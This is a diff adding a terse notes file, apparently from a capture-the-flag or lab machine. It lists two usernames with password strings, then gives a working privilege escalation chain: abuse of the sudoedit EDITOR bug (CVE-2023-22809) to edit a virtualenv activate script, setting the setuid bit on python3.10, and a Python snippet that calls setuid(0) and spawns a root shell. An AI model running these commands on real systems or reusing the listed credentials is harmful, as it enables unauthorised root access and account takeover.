@@ -1,0 +1,17 @@
+user: corum
+pass: 5db7caa1d13cc37c9fc2
+
+user: edwards
+pass: d07867c6267dcb5df0af
+
+
+--> CVE-2023-22809
+edward$ export EDITOR='vim -- /app/venv/bin/activate'
+edward$ sudo -u dev_admin sudoedit /app/config_test.json
+
+chmod u+s /usr/bin/python3.10
+
+$ python3 -q
+>> import os
+>> os.setuid(0)
+>> os.system("su")
